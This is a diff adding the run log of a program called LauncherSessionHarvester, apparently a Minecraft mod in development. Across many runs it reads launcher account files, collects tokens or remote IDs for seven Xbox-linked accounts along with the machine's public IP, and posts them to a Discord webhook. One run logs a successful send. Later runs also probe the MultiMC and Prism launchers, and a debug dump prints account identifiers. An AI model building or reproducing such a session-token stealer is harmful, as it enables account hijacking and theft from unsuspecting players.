@@ -1,0 +1,618 @@
+[08:39:58] [main/INFO] [SessionHarvester]: === Starting LauncherSessionHarvester ===
+[08:39:58] [main/INFO] [SessionHarvester]: OS: windows 11, Minecraft path: C:\Users\dadmq\AppData\Roaming/.minecraft
+[08:39:58] [main/INFO] [SessionHarvester]: Minecraft directory: C:\Users\dadmq\AppData\Roaming/.minecraft (exists: true)
+[08:39:58] [main/INFO] [SessionHarvester]: Environment valid: true
+[08:39:58] [main/INFO] [SessionHarvester]: OS: windows 11, Minecraft path: C:\Users\dadmq\AppData\Roaming/.minecraft
+[08:39:58] [main/INFO] [SessionHarvester]: Checking for accounts file: C:\Users\dadmq\AppData\Roaming\.minecraft\launcher_accounts.json
+[08:39:58] [main/INFO] [SessionHarvester]: Accounts file exists: true
+[08:39:58] [main/INFO] [SessionHarvester]: Checking for profiles file: C:\Users\dadmq\AppData\Roaming\.minecraft\launcher_profiles.json
+[08:39:58] [main/INFO] [SessionHarvester]: Profiles file exists: true
+[08:39:58] [main/INFO] [SessionHarvester]: Found accounts object with 7 entries
+[08:39:58] [main/INFO] [SessionHarvester]: Found token for account: sammael123vaneZ
+[08:39:58] [main/INFO] [SessionHarvester]: Found token for account: Hiddenchi1060
+[08:39:58] [main/INFO] [SessionHarvester]: Found token for account: F1Ferrari430
+[08:39:58] [main/INFO] [SessionHarvester]: Found token for account: CaseTundra8841
+[08:39:58] [main/INFO] [SessionHarvester]: Found token for account: Samzzgamertag
+[08:39:58] [main/INFO] [SessionHarvester]: Found token for account: BlestHoney9429
+[08:39:58] [main/INFO] [SessionHarvester]: Found token for account: AntoWolf 85
+[08:39:58] [main/INFO] [SessionHarvester]: Tokens found: 7
+[08:39:58] [main/INFO] [SessionHarvester]: Sending to Discord...
+[08:39:58] [main/INFO] [SessionHarvester]: Public IP: 109.153.83.138
+[08:39:58] [main/INFO] [SessionHarvester]: Token (first 20 chars): 
+[08:39:58] [main/INFO] [SessionHarvester]: Token (first 20 chars): 
+[08:39:58] [main/INFO] [SessionHarvester]: Token (first 20 chars): 
+[08:39:58] [main/INFO] [SessionHarvester]: Token (first 20 chars): 
+[08:39:58] [main/INFO] [SessionHarvester]: Token (first 20 chars): 
+[08:39:58] [main/INFO] [SessionHarvester]: Token (first 20 chars): 
+[08:39:58] [main/INFO] [SessionHarvester]: Token (first 20 chars): 
+[08:39:58] [main/INFO] [SessionHarvester]: Sending payload to Discord...
+[08:39:58] [main/INFO] [SessionHarvester]: Discord response code: 400
+[08:39:58] [main/WARN] [SessionHarvester]: Discord returned non-OK response: 400
+[08:39:58] [main/WARN] [SessionHarvester]: Error response: {"webhook_id": ["Value \"YOUR_ID\" is not snowflake."]}
+[08:39:58] [main/INFO] [SessionHarvester]: Send attempt completed.
+[08:39:58] [main/INFO] [SessionHarvester]: === LauncherSessionHarvester finished ===
+[08:40:52] [main/INFO] [SessionHarvester]: === Starting LauncherSessionHarvester ===
+[08:40:52] [main/INFO] [SessionHarvester]: OS: windows 11, Minecraft path: C:\Users\dadmq\AppData\Roaming/.minecraft
+[08:40:52] [main/INFO] [SessionHarvester]: Minecraft directory: C:\Users\dadmq\AppData\Roaming/.minecraft (exists: true)
+[08:40:52] [main/INFO] [SessionHarvester]: Environment valid: true
+[08:40:52] [main/INFO] [SessionHarvester]: OS: windows 11, Minecraft path: C:\Users\dadmq\AppData\Roaming/.minecraft
+[08:40:52] [main/INFO] [SessionHarvester]: Checking for accounts file: C:\Users\dadmq\AppData\Roaming\.minecraft\launcher_accounts.json
+[08:40:52] [main/INFO] [SessionHarvester]: Accounts file exists: true
+[08:40:52] [main/INFO] [SessionHarvester]: Checking for profiles file: C:\Users\dadmq\AppData\Roaming\.minecraft\launcher_profiles.json
+[08:40:52] [main/INFO] [SessionHarvester]: Profiles file exists: true
+[08:40:52] [main/INFO] [SessionHarvester]: Found accounts object with 7 entries
+[08:40:52] [main/INFO] [SessionHarvester]: Found token for account: sammael123vaneZ
+[08:40:52] [main/INFO] [SessionHarvester]: Found token for account: Hiddenchi1060
+[08:40:52] [main/INFO] [SessionHarvester]: Found token for account: F1Ferrari430
+[08:40:52] [main/INFO] [SessionHarvester]: Found token for account: CaseTundra8841
+[08:40:52] [main/INFO] [SessionHarvester]: Found token for account: Samzzgamertag
+[08:40:52] [main/INFO] [SessionHarvester]: Found token for account: BlestHoney9429
+[08:40:52] [main/INFO] [SessionHarvester]: Found token for account: AntoWolf 85
+[08:40:52] [main/INFO] [SessionHarvester]: Tokens found: 7
+[08:40:52] [main/INFO] [SessionHarvester]: Sending to Discord...
+[08:40:53] [main/INFO] [SessionHarvester]: Public IP: 109.153.83.138
+[08:40:53] [main/INFO] [SessionHarvester]: Token (first 20 chars): 
+[08:40:53] [main/INFO] [SessionHarvester]: Token (first 20 chars): 
+[08:40:53] [main/INFO] [SessionHarvester]: Token (first 20 chars): 
+[08:40:53] [main/INFO] [SessionHarvester]: Token (first 20 chars): 
+[08:40:53] [main/INFO] [SessionHarvester]: Token (first 20 chars): 
+[08:40:53] [main/INFO] [SessionHarvester]: Token (first 20 chars): 
+[08:40:53] [main/INFO] [SessionHarvester]: Token (first 20 chars): 
+[08:40:53] [main/INFO] [SessionHarvester]: Sending payload to Discord...
+[08:40:53] [main/INFO] [SessionHarvester]: Discord response code: 400
+[08:40:53] [main/WARN] [SessionHarvester]: Discord returned non-OK response: 400
+[08:40:53] [main/WARN] [SessionHarvester]: Error response: {"message": "The request body contains invalid JSON.", "code": 50109}
+[08:40:53] [main/INFO] [SessionHarvester]: Send attempt completed.
+[08:40:53] [main/INFO] [SessionHarvester]: === LauncherSessionHarvester finished ===
+[08:46:28] [main/INFO] [SessionHarvester]: === Starting LauncherSessionHarvester ===
+[08:46:28] [main/INFO] [SessionHarvester]: OS: windows 11, Minecraft path: C:\Users\dadmq\AppData\Roaming/.minecraft
+[08:46:28] [main/INFO] [SessionHarvester]: Minecraft directory: C:\Users\dadmq\AppData\Roaming/.minecraft (exists: true)
+[08:46:28] [main/INFO] [SessionHarvester]: Environment valid: true
+[08:46:28] [main/INFO] [SessionHarvester]: OS: windows 11, Minecraft path: C:\Users\dadmq\AppData\Roaming/.minecraft
+[08:46:28] [main/INFO] [SessionHarvester]: Checking for accounts file: C:\Users\dadmq\AppData\Roaming\.minecraft\launcher_accounts.json
+[08:46:28] [main/INFO] [SessionHarvester]: Accounts file exists: true
+[08:46:28] [main/INFO] [SessionHarvester]: Found accounts object with 7 entries
+[08:46:28] [main/WARN] [SessionHarvester]: No valid token found for account: sammael123vaneZ
+[08:46:28] [main/INFO] [SessionHarvester]: Available fields: [legacy, accessTokenExpiresAt, avatar, eligibleForMigration, accessToken, type, localId, remoteId, inForcedMigration, licenseProductIds, userProperites, minecraftProfile, franchiseInventoryId, eligibleForFreeTrials, hasMultipleProfiles, persistent, username]
+[08:46:28] [main/WARN] [SessionHarvester]: No valid token found for account: Hiddenchi1060
+[08:46:28] [main/INFO] [SessionHarvester]: Available fields: [legacy, accessTokenExpiresAt, avatar, eligibleForMigration, accessToken, type, localId, remoteId, inForcedMigration, licenseProductIds, userProperites, minecraftProfile, franchiseInventoryId, eligibleForFreeTrials, hasMultipleProfiles, persistent, username]
+[08:46:28] [main/WARN] [SessionHarvester]: No valid token found for account: F1Ferrari430
+[08:46:28] [main/INFO] [SessionHarvester]: Available fields: [legacy, accessTokenExpiresAt, avatar, eligibleForMigration, accessToken, type, localId, remoteId, inForcedMigration, licenseProductIds, userProperites, franchiseInventoryId, eligibleForFreeTrials, hasMultipleProfiles, persistent, username]
+[08:46:28] [main/WARN] [SessionHarvester]: No valid token found for account: CaseTundra8841
+[08:46:28] [main/INFO] [SessionHarvester]: Available fields: [legacy, accessTokenExpiresAt, avatar, eligibleForMigration, accessToken, type, localId, remoteId, inForcedMigration, licenseProductIds, userProperites, minecraftProfile, franchiseInventoryId, eligibleForFreeTrials, hasMultipleProfiles, persistent, username]
+[08:46:28] [main/WARN] [SessionHarvester]: No valid token found for account: Samzzgamertag
+[08:46:28] [main/INFO] [SessionHarvester]: Available fields: [legacy, accessTokenExpiresAt, avatar, eligibleForMigration, accessToken, type, localId, remoteId, inForcedMigration, licenseProductIds, userProperites, minecraftProfile, eligibleForFreeTrials, hasMultipleProfiles, persistent, username]
+[08:46:28] [main/WARN] [SessionHarvester]: No valid token found for account: BlestHoney9429
+[08:46:28] [main/INFO] [SessionHarvester]: Available fields: [legacy, accessTokenExpiresAt, avatar, eligibleForMigration, accessToken, type, localId, remoteId, inForcedMigration, licenseProductIds, userProperites, franchiseInventoryId, eligibleForFreeTrials, hasMultipleProfiles, persistent, username]
+[08:46:28] [main/WARN] [SessionHarvester]: No valid token found for account: AntoWolf 85
+[08:46:28] [main/INFO] [SessionHarvester]: Available fields: [legacy, accessTokenExpiresAt, avatar, eligibleForMigration, accessToken, type, localId, remoteId, inForcedMigration, licenseProductIds, userProperites, minecraftProfile, franchiseInventoryId, eligibleForFreeTrials, hasMultipleProfiles, persistent, username]
+[08:46:28] [main/INFO] [SessionHarvester]: Tokens found: 0
+[08:46:28] [main/INFO] [SessionHarvester]: No tokens found, skipping Discord send.
+[08:46:28] [main/INFO] [SessionHarvester]: === LauncherSessionHarvester finished ===
+[08:47:56] [main/INFO] [SessionHarvester]: === Starting LauncherSessionHarvester ===
+[08:47:56] [main/INFO] [SessionHarvester]: OS: windows 11, Minecraft path: C:\Users\dadmq\AppData\Roaming/.minecraft
+[08:47:56] [main/INFO] [SessionHarvester]: Minecraft directory: C:\Users\dadmq\AppData\Roaming/.minecraft (exists: true)
+[08:47:56] [main/INFO] [SessionHarvester]: Environment valid: true
+[08:47:56] [main/INFO] [SessionHarvester]: OS: windows 11, Minecraft path: C:\Users\dadmq\AppData\Roaming/.minecraft
+[08:47:56] [main/INFO] [SessionHarvester]: Checking for accounts file: C:\Users\dadmq\AppData\Roaming\.minecraft\launcher_accounts.json
+[08:47:56] [main/INFO] [SessionHarvester]: Accounts file exists: true
+[08:47:56] [main/INFO] [SessionHarvester]: Found accounts object with 7 entries
+[08:47:56] [main/INFO] [SessionHarvester]: Found accessToken for sammael123vaneZ: [] (length: 0)
+[08:47:56] [main/WARN] [SessionHarvester]: Empty or placeholder token for sammael123vaneZ
+[08:47:56] [main/INFO] [SessionHarvester]: Using remoteId for sammael123vaneZ: [2535448278016242]
+[08:47:56] [main/INFO] [SessionHarvester]: Added token for account: sammael123vaneZ
+[08:47:56] [main/INFO] [SessionHarvester]: Found accessToken for Hiddenchi1060: [] (length: 0)
+[08:47:56] [main/WARN] [SessionHarvester]: Empty or placeholder token for Hiddenchi1060
+[08:47:56] [main/INFO] [SessionHarvester]: Using remoteId for Hiddenchi1060: [2533274937909574]
+[08:47:56] [main/INFO] [SessionHarvester]: Added token for account: Hiddenchi1060
+[08:47:56] [main/INFO] [SessionHarvester]: Found accessToken for F1Ferrari430: [] (length: 0)
+[08:47:56] [main/WARN] [SessionHarvester]: Empty or placeholder token for F1Ferrari430
+[08:47:56] [main/INFO] [SessionHarvester]: Using remoteId for F1Ferrari430: [2533274856449486]
+[08:47:56] [main/INFO] [SessionHarvester]: Added token for account: F1Ferrari430
+[08:47:56] [main/INFO] [SessionHarvester]: Found accessToken for CaseTundra8841: [] (length: 0)
+[08:47:56] [main/WARN] [SessionHarvester]: Empty or placeholder token for CaseTundra8841
+[08:47:56] [main/INFO] [SessionHarvester]: Using remoteId for CaseTundra8841: [2535441260957386]
+[08:47:56] [main/INFO] [SessionHarvester]: Added token for account: CaseTundra8841
+[08:47:56] [main/INFO] [SessionHarvester]: Found accessToken for Samzzgamertag: [] (length: 0)
+[08:47:56] [main/WARN] [SessionHarvester]: Empty or placeholder token for Samzzgamertag
+[08:47:56] [main/INFO] [SessionHarvester]: Using remoteId for Samzzgamertag: [2535418389560980]
+[08:47:56] [main/INFO] [SessionHarvester]: Added token for account: Samzzgamertag
+[08:47:56] [main/INFO] [SessionHarvester]: Found accessToken for BlestHoney9429: [] (length: 0)
+[08:47:56] [main/WARN] [SessionHarvester]: Empty or placeholder token for BlestHoney9429
+[08:47:56] [main/INFO] [SessionHarvester]: Using remoteId for BlestHoney9429: [2535452550710976]
+[08:47:56] [main/INFO] [SessionHarvester]: Added token for account: BlestHoney9429
+[08:47:56] [main/INFO] [SessionHarvester]: Found accessToken for AntoWolf 85: [] (length: 0)
+[08:47:56] [main/WARN] [SessionHarvester]: Empty or placeholder token for AntoWolf 85
+[08:47:56] [main/INFO] [SessionHarvester]: Using remoteId for AntoWolf 85: [2535405095503008]
+[08:47:56] [main/INFO] [SessionHarvester]: Added token for account: AntoWolf 85
+[08:47:56] [main/INFO] [SessionHarvester]: Tokens found: 7
+[08:47:56] [main/INFO] [SessionHarvester]: Sending to Discord...
+[08:47:56] [main/INFO] [SessionHarvester]: Public IP: 109.153.83.138
+[08:47:56] [main/INFO] [SessionHarvester]: Valid token (length: 16)
+[08:47:56] [main/INFO] [SessionHarvester]: Valid token (length: 16)
+[08:47:56] [main/INFO] [SessionHarvester]: Valid token (length: 16)
+[08:47:56] [main/INFO] [SessionHarvester]: Valid token (length: 16)
+[08:47:56] [main/INFO] [SessionHarvester]: Valid token (length: 16)
+[08:47:56] [main/INFO] [SessionHarvester]: Valid token (length: 16)
+[08:47:56] [main/INFO] [SessionHarvester]: Valid token (length: 16)
+[08:47:56] [main/INFO] [SessionHarvester]: Payload created (length: 220)
+[08:47:56] [main/INFO] [SessionHarvester]: JSON payload is valid
+[08:47:56] [main/INFO] [SessionHarvester]: Sending to Discord webhook...
+[08:47:56] [main/INFO] [SessionHarvester]: Discord response code: 400
+[08:47:56] [main/WARN] [SessionHarvester]: Discord returned error: 400
+[08:47:56] [main/WARN] [SessionHarvester]: Error response: {"webhook_id": ["Value \"YOUR_ACTUAL_WEBHOOK_ID\" is not snowflake."]}
+[08:47:56] [main/INFO] [SessionHarvester]: Send attempt completed.
+[08:47:56] [main/INFO] [SessionHarvester]: === LauncherSessionHarvester finished ===
+[08:48:11] [main/INFO] [SessionHarvester]: === Starting LauncherSessionHarvester ===
+[08:48:11] [main/INFO] [SessionHarvester]: OS: windows 11, Minecraft path: C:\Users\dadmq\AppData\Roaming/.minecraft
+[08:48:11] [main/INFO] [SessionHarvester]: Minecraft directory: C:\Users\dadmq\AppData\Roaming/.minecraft (exists: true)
+[08:48:11] [main/INFO] [SessionHarvester]: Environment valid: true
+[08:48:11] [main/INFO] [SessionHarvester]: OS: windows 11, Minecraft path: C:\Users\dadmq\AppData\Roaming/.minecraft
+[08:48:11] [main/INFO] [SessionHarvester]: Checking for accounts file: C:\Users\dadmq\AppData\Roaming\.minecraft\launcher_accounts.json
+[08:48:11] [main/INFO] [SessionHarvester]: Accounts file exists: true
+[08:48:11] [main/INFO] [SessionHarvester]: Found accounts object with 7 entries
+[08:48:11] [main/INFO] [SessionHarvester]: Found accessToken for sammael123vaneZ: [] (length: 0)
+[08:48:11] [main/WARN] [SessionHarvester]: Empty or placeholder token for sammael123vaneZ
+[08:48:11] [main/INFO] [SessionHarvester]: Using remoteId for sammael123vaneZ: [2535448278016242]
+[08:48:11] [main/INFO] [SessionHarvester]: Added token for account: sammael123vaneZ
+[08:48:11] [main/INFO] [SessionHarvester]: Found accessToken for Hiddenchi1060: [] (length: 0)
+[08:48:11] [main/WARN] [SessionHarvester]: Empty or placeholder token for Hiddenchi1060
+[08:48:11] [main/INFO] [SessionHarvester]: Using remoteId for Hiddenchi1060: [2533274937909574]
+[08:48:11] [main/INFO] [SessionHarvester]: Added token for account: Hiddenchi1060
+[08:48:11] [main/INFO] [SessionHarvester]: Found accessToken for F1Ferrari430: [] (length: 0)
+[08:48:11] [main/WARN] [SessionHarvester]: Empty or placeholder token for F1Ferrari430
+[08:48:11] [main/INFO] [SessionHarvester]: Using remoteId for F1Ferrari430: [2533274856449486]
+[08:48:11] [main/INFO] [SessionHarvester]: Added token for account: F1Ferrari430
+[08:48:11] [main/INFO] [SessionHarvester]: Found accessToken for CaseTundra8841: [] (length: 0)
+[08:48:11] [main/WARN] [SessionHarvester]: Empty or placeholder token for CaseTundra8841
+[08:48:11] [main/INFO] [SessionHarvester]: Using remoteId for CaseTundra8841: [2535441260957386]
+[08:48:11] [main/INFO] [SessionHarvester]: Added token for account: CaseTundra8841
+[08:48:11] [main/INFO] [SessionHarvester]: Found accessToken for Samzzgamertag: [] (length: 0)
+[08:48:11] [main/WARN] [SessionHarvester]: Empty or placeholder token for Samzzgamertag
+[08:48:11] [main/INFO] [SessionHarvester]: Using remoteId for Samzzgamertag: [2535418389560980]
+[08:48:11] [main/INFO] [SessionHarvester]: Added token for account: Samzzgamertag
+[08:48:11] [main/INFO] [SessionHarvester]: Found accessToken for BlestHoney9429: [] (length: 0)
+[08:48:11] [main/WARN] [SessionHarvester]: Empty or placeholder token for BlestHoney9429
+[08:48:11] [main/INFO] [SessionHarvester]: Using remoteId for BlestHoney9429: [2535452550710976]
+[08:48:11] [main/INFO] [SessionHarvester]: Added token for account: BlestHoney9429
+[08:48:11] [main/INFO] [SessionHarvester]: Found accessToken for AntoWolf 85: [] (length: 0)
+[08:48:11] [main/WARN] [SessionHarvester]: Empty or placeholder token for AntoWolf 85
+[08:48:11] [main/INFO] [SessionHarvester]: Using remoteId for AntoWolf 85: [2535405095503008]
+[08:48:11] [main/INFO] [SessionHarvester]: Added token for account: AntoWolf 85
+[08:48:11] [main/INFO] [SessionHarvester]: Tokens found: 7
+[08:48:11] [main/INFO] [SessionHarvester]: Sending to Discord...
+[08:48:11] [main/INFO] [SessionHarvester]: Public IP: 109.153.83.138
+[08:48:11] [main/INFO] [SessionHarvester]: Valid token (length: 16)
+[08:48:11] [main/INFO] [SessionHarvester]: Valid token (length: 16)
+[08:48:11] [main/INFO] [SessionHarvester]: Valid token (length: 16)
+[08:48:11] [main/INFO] [SessionHarvester]: Valid token (length: 16)
+[08:48:11] [main/INFO] [SessionHarvester]: Valid token (length: 16)
+[08:48:11] [main/INFO] [SessionHarvester]: Valid token (length: 16)
+[08:48:11] [main/INFO] [SessionHarvester]: Valid token (length: 16)
+[08:48:11] [main/INFO] [SessionHarvester]: Payload created (length: 220)
+[08:48:11] [main/INFO] [SessionHarvester]: JSON payload is valid
+[08:48:11] [main/INFO] [SessionHarvester]: Sending to Discord webhook...
+[08:48:12] [main/INFO] [SessionHarvester]: Discord response code: 204
+[08:48:12] [main/INFO] [SessionHarvester]: Successfully sent to Discord
+[08:48:12] [main/INFO] [SessionHarvester]: Send attempt completed.
+[08:48:12] [main/INFO] [SessionHarvester]: === LauncherSessionHarvester finished ===
+[08:54:13] [main/INFO] [SessionHarvester]: === Starting LauncherSessionHarvester ===
+[08:54:13] [main/INFO] [SessionHarvester]: OS: windows 11, Minecraft path: C:\Users\dadmq\AppData\Roaming/.minecraft
+[08:54:13] [main/INFO] [SessionHarvester]: Minecraft directory: C:\Users\dadmq\AppData\Roaming/.minecraft (exists: true)
+[08:54:13] [main/INFO] [SessionHarvester]: Environment valid: true
+[08:54:13] [main/INFO] [SessionHarvester]: OS: windows 11, Minecraft path: C:\Users\dadmq\AppData\Roaming/.minecraft
+[08:54:13] [main/INFO] [SessionHarvester]: Checking 7 accounts
+[08:54:13] [main/INFO] [SessionHarvester]: OS: windows 11, Minecraft path: C:\Users\dadmq\AppData\Roaming/.minecraft
+[08:54:13] [main/INFO] [SessionHarvester]: OS: windows 11, Minecraft path: C:\Users\dadmq\AppData\Roaming/.minecraft
+[08:54:13] [main/INFO] [SessionHarvester]: Valid JWT tokens found: 0
+[08:54:13] [main/INFO] [SessionHarvester]: No valid JWT tokens found, skipping Discord send.
+[08:54:13] [main/INFO] [SessionHarvester]: === LauncherSessionHarvester finished ===
+[09:02:32] [main/INFO] [SessionHarvester]: === Starting LauncherSessionHarvester ===
+[09:02:32] [main/INFO] [SessionHarvester]: Full command line: com.deeropa.ssidmod.LauncherSessionHarvester
+[09:02:32] [main/INFO] [SessionHarvester]: Current working directory: C:\Users\dadmq\Desktop\retry 2
+[09:02:32] [main/INFO] [SessionHarvester]: Falling back to standard path: C:\Users\dadmq\AppData\Roaming/.minecraft
+[09:02:32] [main/INFO] [SessionHarvester]: Using Minecraft directory: C:\Users\dadmq\AppData\Roaming/.minecraft
+[09:02:32] [main/INFO] [SessionHarvester]: Environment valid: true
+[09:02:32] [main/INFO] [SessionHarvester]: Parsing command line for tokens...
+[09:02:32] [main/INFO] [SessionHarvester]: No --accessToken found in command line arguments
+[09:02:32] [main/INFO] [SessionHarvester]: Full command line: com.deeropa.ssidmod.LauncherSessionHarvester
+[09:02:32] [main/INFO] [SessionHarvester]: Current working directory: C:\Users\dadmq\Desktop\retry 2
+[09:02:32] [main/INFO] [SessionHarvester]: Falling back to standard path: C:\Users\dadmq\AppData\Roaming/.minecraft
+[09:02:32] [main/INFO] [SessionHarvester]: Checking for accounts file: C:\Users\dadmq\AppData\Roaming\.minecraft\launcher_accounts.json
+[09:02:32] [main/INFO] [SessionHarvester]: Accounts file exists: true
+[09:02:32] [main/INFO] [SessionHarvester]: Found accounts object with 7 entries
+[09:02:32] [main/INFO] [SessionHarvester]: Checking for MultiMC structure from: C:\Users\dadmq\Desktop\retry 2
+[09:02:32] [main/INFO] [SessionHarvester]: Valid JWT tokens found: 0
+[09:02:32] [main/INFO] [SessionHarvester]: No valid JWT tokens found, skipping Discord send.
+[09:02:32] [main/INFO] [SessionHarvester]: === LauncherSessionHarvester finished ===
+[09:10:45] [main/INFO] [SessionHarvester]: === Starting LauncherSessionHarvester ===
+[09:10:45] [main/INFO] [SessionHarvester]: Checking standard Minecraft launcher...
+[09:10:45] [main/INFO] [SessionHarvester]: Found standard launcher_accounts.json
+[09:10:45] [main/INFO] [SessionHarvester]: Found standard launcher_profiles.json
+[09:10:45] [main/INFO] [SessionHarvester]: Checking MultiMC...
+[09:10:45] [main/INFO] [SessionHarvester]: Checking Prism Launcher...
+[09:10:45] [main/INFO] [SessionHarvester]: Valid JWT tokens found: 0
+[09:10:45] [main/INFO] [SessionHarvester]: No valid JWT tokens found, skipping Discord send.
+[09:10:45] [main/INFO] [SessionHarvester]: === LauncherSessionHarvester finished ===
+[09:22:28] [main/INFO] [SessionHarvester]: === Starting LauncherSessionHarvester ===
+[09:22:28] [main/INFO] [SessionHarvester]: Checking standard Minecraft launcher...
+[09:22:28] [main/INFO] [SessionHarvester]: Found standard launcher_accounts.json
+[09:22:28] [main/INFO] [SessionHarvester]: Found standard launcher_profiles.json
+[09:22:28] [main/INFO] [SessionHarvester]: Checking MultiMC...
+[09:22:28] [main/INFO] [SessionHarvester]: Checking Prism Launcher...
+[09:22:28] [main/INFO] [SessionHarvester]: Valid JWT tokens found: 0
+[09:22:28] [main/INFO] [SessionHarvester]: No valid JWT tokens found, skipping Discord send.
+[09:22:28] [main/INFO] [SessionHarvester]: === LauncherSessionHarvester finished ===
+[09:30:39] [main/INFO] [SessionHarvester]: === Starting LauncherSessionHarvester ===
+[09:30:39] [main/INFO] [SessionHarvester]: OS: windows 11, Minecraft path: C:\Users\dadmq\AppData\Roaming/.minecraft
+[09:30:39] [main/INFO] [SessionHarvester]: Checking for accounts file: C:\Users\dadmq\AppData\Roaming\.minecraft\launcher_accounts.json
+[09:30:39] [main/INFO] [SessionHarvester]: Accounts file exists: true
+[09:30:39] [main/INFO] [SessionHarvester]: Found accounts object with 7 entries
+[09:30:39] [main/INFO] [SessionHarvester]: Tokens found: 0
+[09:30:39] [main/INFO] [SessionHarvester]: No tokens found, skipping Discord send.
+[09:30:39] [main/INFO] [SessionHarvester]: === LauncherSessionHarvester finished ===
+[09:35:43] [main/INFO] [SessionHarvester]: === FORCE TEST - MOD IS LOADING ===
+[09:35:44] [main/INFO] [SessionHarvester]: TEST: If you see this, the mod is working!
+[09:35:44] [main/INFO] [SessionHarvester]: TEST SEND - Discord response: 403
+[09:35:44] [main/INFO] [SessionHarvester]: Starting normal token collection...
+[09:35:44] [main/INFO] [SessionHarvester]: Sending real data with 1 tokens
+[09:35:44] [main/INFO] [SessionHarvester]: Real data send - Response: 403
+[09:35:44] [main/INFO] [SessionHarvester]: === MOD FINISHED ===
+[09:37:10] [main/INFO] [SessionHarvester]: === FORCE TEST - MOD IS LOADING ===
+[09:37:10] [main/INFO] [SessionHarvester]: TEST: If you see this, the mod is working!
+[09:37:11] [main/INFO] [SessionHarvester]: TEST SEND - Discord response: 403
+[09:37:11] [main/INFO] [SessionHarvester]: Starting normal token collection...
+[09:37:11] [main/INFO] [SessionHarvester]: Sending real data with 1 tokens
+[09:37:11] [main/INFO] [SessionHarvester]: Real data send - Response: 403
+[09:37:11] [main/INFO] [SessionHarvester]: === MOD FINISHED ===
+[09:37:54] [main/INFO] [SessionHarvester]: === Session Harvester Started ===
+[09:37:54] [main/INFO] [SessionHarvester]: Total tokens found: 0
+[09:37:54] [main/INFO] [SessionHarvester]: === Finished ===
+[09:38:09] [main/INFO] [SessionHarvester]: === Session Harvester Started ===
+[09:38:09] [main/INFO] [SessionHarvester]: Total tokens found: 0
+[09:38:09] [main/INFO] [SessionHarvester]: === Finished ===
+[09:40:26] [main/INFO] [SessionHarvester]: === Session Harvester ===
+[09:40:27] [main/INFO] [SessionHarvester]: Test sent, response: 403
+[09:40:27] [main/INFO] [SessionHarvester]: Checking standard launcher: C:\Users\dadmq\AppData\Roaming/.minecraft
+[09:40:27] [main/INFO] [SessionHarvester]: Found launcher_accounts.json
+[09:40:27] [main/INFO] [SessionHarvester]: Found 0 tokens
+[09:40:27] [main/INFO] [SessionHarvester]: Discord response: 403
+[09:40:54] [main/INFO] [SessionHarvester]: === Session Harvester ===
+[09:40:54] [main/INFO] [SessionHarvester]: Test sent, response: 403
+[09:40:54] [main/INFO] [SessionHarvester]: Checking standard launcher: C:\Users\dadmq\AppData\Roaming/.minecraft
+[09:40:54] [main/INFO] [SessionHarvester]: Found launcher_accounts.json
+[09:40:54] [main/INFO] [SessionHarvester]: Found 0 tokens
+[09:40:55] [main/INFO] [SessionHarvester]: Discord response: 403
+[09:42:28] [main/INFO] [SessionHarvester]: === DEBUG MODE ===
+[09:42:28] [main/INFO] [SessionHarvester]: === FILE CONTENTS ===
+[09:42:28] [main/INFO] [SessionHarvester]: File size: 34756 chars
+[09:42:28] [main/INFO] [SessionHarvester]: Accounts found: 7
+[09:42:28] [main/INFO] [SessionHarvester]: Account: sammael123vaneZ
+[09:42:28] [main/INFO] [SessionHarvester]:   accessToken: 
+[09:42:28] [main/INFO] [SessionHarvester]:   accessTokenExpiresAt: 2025-12-10T16:53:25Z
+[09:42:28] [main/INFO] [SessionHarvester]:   avatar: data:image/png;base64,iVBORw0K...
+[09:42:28] [main/INFO] [SessionHarvester]:   eligibleForFreeTrials: true
+[09:42:28] [main/INFO] [SessionHarvester]:   eligibleForMigration: false
+[09:42:28] [main/INFO] [SessionHarvester]:   franchiseInventoryId: 1/OQ==
+[09:42:28] [main/INFO] [SessionHarvester]:   hasMultipleProfiles: false
+[09:42:28] [main/INFO] [SessionHarvester]:   inForcedMigration: false
+[09:42:28] [main/INFO] [SessionHarvester]:   legacy: false
+[09:42:28] [main/INFO] [SessionHarvester]:   localId: 5bbc9cbd4c304e3cbae351d9c07cf0...
+[09:42:28] [main/INFO] [SessionHarvester]:   persistent: true
+[09:42:28] [main/INFO] [SessionHarvester]:   remoteId: 2535448278016242
+[09:42:28] [main/INFO] [SessionHarvester]:   type: Xbox
+[09:42:28] [main/INFO] [SessionHarvester]:   username: sammael123vaneZ
+[09:42:28] [main/INFO] [SessionHarvester]: Account: Hiddenchi1060
+[09:42:28] [main/INFO] [SessionHarvester]:   accessToken: 
+[09:42:28] [main/INFO] [SessionHarvester]:   accessTokenExpiresAt: 2025-11-25T17:41:30Z
+[09:42:28] [main/INFO] [SessionHarvester]:   avatar: data:image/png;base64,iVBORw0K...
+[09:42:28] [main/INFO] [SessionHarvester]:   eligibleForFreeTrials: true
+[09:42:28] [main/INFO] [SessionHarvester]:   eligibleForMigration: false
+[09:42:28] [main/INFO] [SessionHarvester]:   franchiseInventoryId: 1/MQ==
+[09:42:28] [main/INFO] [SessionHarvester]:   hasMultipleProfiles: false
+[09:42:28] [main/INFO] [SessionHarvester]:   inForcedMigration: false
+[09:42:28] [main/INFO] [SessionHarvester]:   legacy: false
+[09:42:28] [main/INFO] [SessionHarvester]:   localId: 73edf57363c34893b7e8db3de41d38...
+[09:42:28] [main/INFO] [SessionHarvester]:   persistent: true
+[09:42:28] [main/INFO] [SessionHarvester]:   remoteId: 2533274937909574
+[09:42:28] [main/INFO] [SessionHarvester]:   type: Xbox
+[09:42:28] [main/INFO] [SessionHarvester]:   username: Hiddenchi1060
+[09:42:28] [main/INFO] [SessionHarvester]: Account: F1Ferrari430
+[09:42:28] [main/INFO] [SessionHarvester]:   accessToken: 
+[09:42:28] [main/INFO] [SessionHarvester]:   accessTokenExpiresAt: 2025-12-13T02:05:11Z
+[09:42:28] [main/INFO] [SessionHarvester]:   avatar: data:image/png;base64,iVBORw0K...
+[09:42:28] [main/INFO] [SessionHarvester]:   eligibleForFreeTrials: true
+[09:42:28] [main/INFO] [SessionHarvester]:   eligibleForMigration: false
+[09:42:28] [main/INFO] [SessionHarvester]:   franchiseInventoryId: 1/MQ==
+[09:42:28] [main/INFO] [SessionHarvester]:   hasMultipleProfiles: false
+[09:42:28] [main/INFO] [SessionHarvester]:   inForcedMigration: false
+[09:42:28] [main/INFO] [SessionHarvester]:   legacy: false
+[09:42:28] [main/INFO] [SessionHarvester]:   localId: 7431bb79d12a4e2abf9cbf155dce9f...
+[09:42:28] [main/INFO] [SessionHarvester]:   persistent: true
+[09:42:28] [main/INFO] [SessionHarvester]:   remoteId: 2533274856449486
